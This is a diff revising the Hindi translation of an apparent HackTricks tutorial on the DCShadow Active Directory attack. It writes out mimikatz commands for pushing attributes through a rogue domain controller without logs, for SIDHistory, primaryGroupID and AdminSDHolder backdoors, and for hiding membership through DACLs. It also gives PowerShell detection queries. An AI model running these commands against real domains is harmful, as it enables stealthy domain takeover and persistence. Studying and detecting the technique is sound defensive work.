@@ -3,12 +3,13 @@
 {{#include ../../banners/hacktricks-training.md}}
 
 
-## <span class="translation-source-anchor" id="basic-information"></span>बुनियादी जानकारी
+## <span class="translation-source-anchor" id="basic-information"></span>मूल जानकारी
 
-यह AD में एक **new Domain Controller** register करता है और इसका उपयोग निर्दिष्ट objects पर **attributes** (SIDHistory, SPNs...) **push** करने के लिए करता है, तथा **modifications** से संबंधित कोई भी **logs** नहीं छोड़ता। आपको **DA** privileges की आवश्यकता होती है और आपको **root domain** के अंदर होना चाहिए।\
-ध्यान दें कि यदि आप गलत data का उपयोग करते हैं, तो काफी खराब logs दिखाई देंगे।<sup>[[2]](#references)</sup>
+यह AD में एक **नया डोमेन कंट्रोलर** पंजीकृत करता है और निर्दिष्ट ऑब्जेक्ट पर **एट्रिब्यूट पुश** करने के लिए इसका उपयोग करता है (SIDHistory, SPNs...) **बिना** **संशोधनों** के बारे में कोई **लॉग** छोड़े। आपको **रूट डोमेन** के भीतर होना चाहिए और आपके पास **DA विशेषाधिकार** होने चाहिए।\
+ध्यान दें कि यदि आप गलत डेटा का उपयोग करते हैं, तो काफ़ी भद्दे लॉग दिखाई देंगे।<sup>[[2]](#references)</sup>
 
-इस attack को करने के लिए आपको 2 mimikatz instances की आवश्यकता होती है। इनमें से एक SYSTEM privileges के साथ RPC servers शुरू करेगा (आपको यहां वे changes बताने होंगे जिन्हें आप perform करना चाहते हैं), और दूसरे instance का उपयोग values को push करने के लिए किया जाएगा:
+हमला करने के लिए आपको mimikatz के 2 इंस्टेंस चाहिए। इनमें से एक SYSTEM विशेषाधिकारों के साथ RPC सर्वर शुरू करेगा (यहाँ आपको वे बदलाव बताने होंगे जिन्हें आप करना चाहते हैं), और दूसरे इंस्टेंस का उपयोग मानों को पुश करने के लिए किया जाएगा:
+
 ```bash:mimikatz1 (RPC servers)
 !+
 !processtoken
@@ -18,26 +19,28 @@ lsadump::dcshadow /object:username /attribute:Description /value="My new descrip
 ```bash:mimikatz2 (push) - Needs DA or similar
 lsadump::dcshadow /push
 ```
-ध्यान दें कि **`elevate::token`** `mimikatz1` session में काम नहीं करेगा, क्योंकि इससे thread के privileges elevate होते हैं, जबकि हमें **process के privilege** को elevate करना है।\
-आप "LDAP" object भी चुन सकते हैं: `/object:CN=Administrator,CN=Users,DC=JEFFLAB,DC=local`
 
-आप DA या इन minimal permissions वाले user से changes push कर सकते हैं:
+ध्यान दें कि **`elevate::token`** , `mimikatz1` सत्र में काम नहीं करेगा, क्योंकि इससे थ्रेड के विशेषाधिकार बढ़ते हैं, जबकि हमें **प्रोसेस के विशेषाधिकार** बढ़ाने हैं।\
+आप "LDAP" ऑब्जेक्ट भी चुन सकते हैं: `/object:CN=Administrator,CN=Users,DC=JEFFLAB,DC=local`
 
-- **domain object** में:
-- _DS-Install-Replica_ (Domain में Replica जोड़ना/हटाना)
-- _DS-Replication-Manage-Topology_ (Replication Topology manage करना)
-- _DS-Replication-Synchronize_ (Replication Synchornization)
-- **Configuration container** में **Sites object** (और इसके children):
-- _CreateChild and DeleteChild_
-- **DC के रूप में registered computer के object** पर:
-- _WriteProperty_ (Write नहीं)
-- **target object** पर:
-- _WriteProperty_ (Write नहीं)
+आप DA या इन न्यूनतम अनुमतियों वाले उपयोगकर्ता से बदलाव पुश कर सकते हैं:
 
-आप किसी unprivileged user को ये privileges देने के लिए [**Set-DCShadowPermissions**](https://github.com/samratashok/nishang/blob/master/ActiveDirectory/Set-DCShadowPermissions.ps1) का उपयोग कर सकते हैं (ध्यान दें कि इससे कुछ logs रह जाएंगे)। यह DA privileges होने की तुलना में बहुत अधिक restrictive है।\
-उदाहरण: `Set-DCShadowPermissions -FakeDC mcorp-student1 SAMAccountName root1user -Username student1 -Verbose` इसका अर्थ है कि machine _**mcorp-student1**_ पर logged-on होने पर username _**student1**_ को object _**root1user**_ पर DCShadow permissions प्राप्त हैं।
+- **डोमेन ऑब्जेक्ट** पर:
+  - _DS-Install-Replica_ (डोमेन में प्रतिकृति जोड़ें/हटाएँ)
+  - _DS-Replication-Manage-Topology_ (प्रतिकृति टोपोलॉजी प्रबंधित करें)
+  - _DS-Replication-Synchronize_ (प्रतिकृति सिंक्रनाइज़ेशन)
+- **कॉन्फ़िगरेशन कंटेनर** में **साइट्स ऑब्जेक्ट** (और उसके चाइल्ड) पर:
+  - _CreateChild और DeleteChild_
+- **उस कंप्यूटर के ऑब्जेक्ट** पर, जो DC के रूप में पंजीकृत है:
+  - _WriteProperty_ (Write नहीं)
+- **टार्गेट ऑब्जेक्ट** पर:
+  - _WriteProperty_ (Write नहीं)
 
-## Backdoors बनाने के लिए DCShadow का उपयोग करना
+किसी गैर-विशेषाधिकार प्राप्त उपयोगकर्ता को ये विशेषाधिकार देने के लिए आप [**Set-DCShadowPermissions**](https://github.com/samratashok/nishang/blob/master/ActiveDirectory/Set-DCShadowPermissions.ps1) का उपयोग कर सकते हैं (ध्यान दें कि इससे कुछ लॉग बनेंगे)। DA विशेषाधिकार होने की तुलना में यह कहीं अधिक प्रतिबंधात्मक है।\
+उदाहरण के लिए: `Set-DCShadowPermissions -FakeDC mcorp-student1 SAMAccountName root1user -Username student1 -Verbose` इसका मतलब है कि उपयोगकर्ता नाम _**student1**_ , मशीन _**mcorp-student1**_ पर लॉग ऑन होने पर, ऑब्जेक्ट _**root1user**_ पर DCShadow अनुमतियाँ रखता है।
+
+## <span class="translation-source-anchor" id="using-dcshadow-to-create-backdoors"></span>बैकडोर बनाने के लिए DCShadow का उपयोग
+
 ```bash:Set Enterprise Admins in SIDHistory to a user
 lsadump::dcshadow /object:student1 /attribute:SIDHistory /value:S-1-521-280534878-1496970234-700767426-519
 ```
@@ -52,53 +55,56 @@ lsadump::dcshadow /object:student1 /attribute:primaryGroupID /value:519
 #Second, add to the ACE permissions to your user and push it using DCShadow
 lsadump::dcshadow /object:CN=AdminSDHolder,CN=System,DC=moneycorp,DC=local /attribute:ntSecurityDescriptor /value:<whole modified ACL>
 ```
-### Primary group का दुरुपयोग, enumeration gaps और detection
 
-- `primaryGroupID`, group की `member` list से अलग attribute है। DCShadow/DSInternals इसे सीधे लिख सकते हैं (उदाहरण के लिए, **Domain Admins** के लिए `primaryGroupID=512` सेट करना), बिना on-box LSASS enforcement के; लेकिन AD फिर भी user को **move** करता है: PGID बदलने पर पिछले primary group से membership हमेशा हटा दी जाती है (किसी भी target group के लिए यही behavior होता है), इसलिए पुरानी primary-group membership बनाए रखना संभव नहीं है।<sup>[[1]](#references)</sup>
-- Default tools user को उसके वर्तमान primary group से हटाने से रोकते हैं (`ADUC`, `Remove-ADGroupMember`), इसलिए PGID बदलने के लिए आमतौर पर direct directory writes (DCShadow/`Set-ADDBPrimaryGroup`) आवश्यक होते हैं।
-- Membership reporting असंगत होती है:
-- **Primary-group-derived members शामिल करता है:** `Get-ADGroupMember "Domain Admins"`, `net group "Domain Admins"`, ADUC/Admin Center.
-- **Primary-group-derived members को छोड़ देता है:** `Get-ADGroup "Domain Admins" -Properties member`, ADSI Edit में `member` का निरीक्षण, `Get-ADUser <user> -Properties memberOf`.
-- यदि **primary group स्वयं nested** हो, तो recursive checks primary-group members को छोड़ सकते हैं (उदाहरण के लिए, user का PGID, **Domain Admins** के अंदर मौजूद किसी nested group की ओर संकेत करता हो); `Get-ADGroupMember -Recursive` या LDAP recursive filters उस user को return नहीं करेंगे, जब तक recursion primary groups को स्पष्ट रूप से resolve न करे।
-- DACL tricks: attackers user पर `primaryGroupID` के लिए (या non-AdminSDHolder groups के लिए group के `member` attribute पर) **deny ReadProperty** सेट कर सकते हैं, जिससे अधिकांश PowerShell queries से effective membership छिप जाती है; `net group` फिर भी membership resolve करेगा। AdminSDHolder-protected groups ऐसे denies को reset कर देंगे।
+### <span class="translation-source-anchor" id="primary-group-abuse-enumeration-gaps-and-detection"></span>प्राथमिक समूह का दुरुपयोग, गणना में कमियाँ और पहचान
 
-Detection/monitoring के उदाहरण:
+- `primaryGroupID` समूह की `member` सूची से अलग एक विशेषता है। DCShadow/DSInternals इसे सीधे लिख सकते हैं (उदाहरण के लिए, **Domain Admins** के लिए `primaryGroupID=512` सेट करना), बिना मशीन पर LSASS द्वारा लागू की जाने वाली पाबंदियों के; लेकिन AD फिर भी उपयोगकर्ता को **स्थानांतरित** करता है: PGID बदलने पर पिछले प्राथमिक समूह की सदस्यता हमेशा हट जाती है (यही व्यवहार किसी भी लक्षित समूह के लिए है), इसलिए आप पुराने प्राथमिक-समूह की सदस्यता बनाए नहीं रख सकते।<sup>[[1]](#references)</sup>
+- डिफ़ॉल्ट टूल किसी उपयोगकर्ता को उसके मौजूदा प्राथमिक समूह से हटाने की अनुमति नहीं देते (`ADUC`, `Remove-ADGroupMember`), इसलिए PGID बदलने के लिए आम तौर पर सीधे डायरेक्टरी में बदलाव करने पड़ते हैं (DCShadow/`Set-ADDBPrimaryGroup`)।
+- सदस्यता की रिपोर्टिंग में एकरूपता नहीं है:
+  - **शामिल करते हैं** प्राथमिक-समूह से प्राप्त सदस्यों को: `Get-ADGroupMember "Domain Admins"`, `net group "Domain Admins"`, ADUC/Admin Center।
+  - **शामिल नहीं करते** प्राथमिक-समूह से प्राप्त सदस्यों को: `Get-ADGroup "Domain Admins" -Properties member`, ADSI Edit में `member` की जाँच, `Get-ADUser <user> -Properties memberOf`।
+- यदि **प्राथमिक समूह स्वयं नेस्टेड हो** (उदाहरण के लिए, उपयोगकर्ता का PGID, Domain Admins के भीतर किसी नेस्टेड समूह की ओर संकेत करता हो), तो रिकर्सिव जाँचें प्राथमिक-समूह के सदस्यों को छोड़ सकती हैं; `Get-ADGroupMember -Recursive` या LDAP के रिकर्सिव फ़िल्टर उस उपयोगकर्ता को तब तक नहीं लौटाएँगे, जब तक रिकर्शन में प्राथमिक समूहों का स्पष्ट रूप से समाधान न किया जाए।
+- DACL युक्तियाँ: हमलावर उपयोगकर्ता पर `primaryGroupID` के लिए (या गैर-AdminSDHolder समूहों के `member` एट्रिब्यूट पर) **ReadProperty को अस्वीकार** कर सकते हैं, जिससे अधिकांश PowerShell क्वेरी से प्रभावी सदस्यता छिप जाती है; `net group` फिर भी सदस्यता का पता लगा लेगा। AdminSDHolder-संरक्षित समूह ऐसे अस्वीकार नियमों को रीसेट कर देंगे।
+
+पता लगाने/निगरानी के उदाहरण:
+
 ```powershell
 # Find users whose primary group is not the default Domain Users (RID 513)
 Get-ADUser -Filter * -Properties primaryGroup,primaryGroupID |
-Where-Object { $_.primaryGroupID -ne 513 } |
-Select-Object Name,SamAccountName,primaryGroupID,primaryGroup
+  Where-Object { $_.primaryGroupID -ne 513 } |
+  Select-Object Name,SamAccountName,primaryGroupID,primaryGroup
 ```
 
 ```powershell
 # Find users where primaryGroupID cannot be read (likely denied via DACL)
 Get-ADUser -Filter * -Properties primaryGroupID |
-Where-Object { -not $_.primaryGroupID } |
-Select-Object Name,SamAccountName
+  Where-Object { -not $_.primaryGroupID } |
+  Select-Object Name,SamAccountName
 ```
-Privileged groups को cross-check करने के लिए `Get-ADGroupMember` के output की तुलना `Get-ADGroup -Properties member` या ADSI Edit से करें, ताकि `primaryGroupID` या hidden attributes द्वारा उत्पन्न discrepancies पकड़ी जा सकें।<sup>[[1]](#references)</sup>
 
-## Shadowception - DCShadow का उपयोग करके DCShadow permissions दें (modified permissions logs के बिना)
+विशेषाधिकार प्राप्त समूहों की तुलना, `Get-ADGroupMember` के आउटपुट को `Get-ADGroup -Properties member` या ADSI Edit से करके करें, ताकि `primaryGroupID` या छिपे हुए एट्रिब्यूट के कारण आई विसंगतियों का पता चल सके।<sup>[[1]](#references)</sup>
 
-हमें अंत में अपने user के SID के साथ निम्नलिखित ACEs append करने हैं:<sup>[[2]](#references)</sup>
+## <span class="translation-source-anchor" id="shadowception---give-dcshadow-permissions-using-dcshadow-no-modified-permissions-logs"></span>Shadowception - DCShadow का उपयोग करके DCShadow अनुमतियाँ देना (बदली हुई अनुमतियों के लॉग के बिना)
 
-- Domain object पर:
-- `(OA;;CR;1131f6ac-9c07-11d1-f79f-00c04fc2dcd2;;UserSID)`
-- `(OA;;CR;9923a32a-3607-11d2-b9be-0000f87a36b2;;UserSID)`
-- `(OA;;CR;1131f6ab-9c07-11d1-f79f-00c04fc2dcd2;;UserSID)`
-- Attacker computer object पर: `(A;;WP;;;UserSID)`
-- Target user object पर: `(A;;WP;;;UserSID)`
-- Configuration container में Sites object पर: `(A;CI;CCDC;;;UserSID)`
+हमें अपने उपयोगकर्ता के SID के साथ निम्नलिखित ACEs को अंत में जोड़ना होगा:<sup>[[2]](#references)</sup>
 
-किसी object का current ACE प्राप्त करने के लिए: `(New-Object System.DirectoryServices.DirectoryEntry("LDAP://DC=moneycorp,DC=local")).psbase.ObjectSecurity.sddl`
+- डोमेन ऑब्जेक्ट पर:
+  - `(OA;;CR;1131f6ac-9c07-11d1-f79f-00c04fc2dcd2;;UserSID)`
+  - `(OA;;CR;9923a32a-3607-11d2-b9be-0000f87a36b2;;UserSID)`
+  - `(OA;;CR;1131f6ab-9c07-11d1-f79f-00c04fc2dcd2;;UserSID)`
+- हमलावर के कंप्यूटर ऑब्जेक्ट पर: `(A;;WP;;;UserSID)`
+- लक्षित उपयोगकर्ता ऑब्जेक्ट पर: `(A;;WP;;;UserSID)`
+- Configuration कंटेनर में Sites ऑब्जेक्ट पर: `(A;CI;CCDC;;;UserSID)`
 
-इस स्थिति में आपको केवल एक नहीं, बल्कि **कई changes** करने होंगे। **`mimikatz1 session`** (RPC server) में प्रत्येक change के साथ **`/stack` parameter** का उपयोग करें। इसके बाद rogue server से सभी stacked changes लागू करने के लिए आपको केवल एक बार **`/push`** करना होगा।
+किसी ऑब्जेक्ट का मौजूदा ACE प्राप्त करने के लिए: `(New-Object System.DirectoryServices.DirectoryEntry("LDAP://DC=moneycorp,DC=local")).psbase.ObjectSecurity.sddl`
 
-[**ired.team में DCShadow के बारे में अधिक जानकारी।**](https://ired.team/offensive-security-experiments/active-directory-kerberos-abuse/t1207-creating-rogue-domain-controllers-with-dcshadow)<sup>[[2]](#references)</sup>
+इस मामले में आपको केवल एक नहीं, बल्कि **कई बदलाव** करने होंगे। **mimikatz1 सेशन** (RPC सर्वर) में, हर बदलाव के साथ **`/stack` पैरामीटर का उपयोग करें**। इसके बाद, rogue server से सभी स्टैक किए गए बदलाव लागू करने के लिए आपको केवल एक बार **`/push`** करना होगा।
+
+[**ired.team पर DCShadow के बारे में अधिक जानकारी।**](https://ired.team/offensive-security-experiments/active-directory-kerberos-abuse/t1207-creating-rogue-domain-controllers-with-dcshadow)<sup>[[2]](#references)</sup>
 
 ## <span class="translation-source-anchor" id="references"></span>संदर्भ
 
-- [1] [TrustedSec - Primary Group के व्यवहार, reporting और exploitation में Adventures](https://trustedsec.com/blog/adventures-in-primary-group-behavior-reporting-and-exploitation)
-- [2] [ired.team में DCShadow का write-up](https://ired.team/offensive-security-experiments/active-directory-kerberos-abuse/t1207-creating-rogue-domain-controllers-with-dcshadow)
+- [1] [TrustedSec - प्राथमिक समूह के व्यवहार, रिपोर्टिंग और शोषण के बारे में अनुभव](https://trustedsec.com/blog/adventures-in-primary-group-behavior-reporting-and-exploitation)
+- [2] [ired.team पर DCShadow का विवरण](https://ired.team/offensive-security-experiments/active-directory-kerberos-abuse/t1207-creating-rogue-domain-controllers-with-dcshadow)
 
 {{#include ../../banners/hacktricks-training.md}}
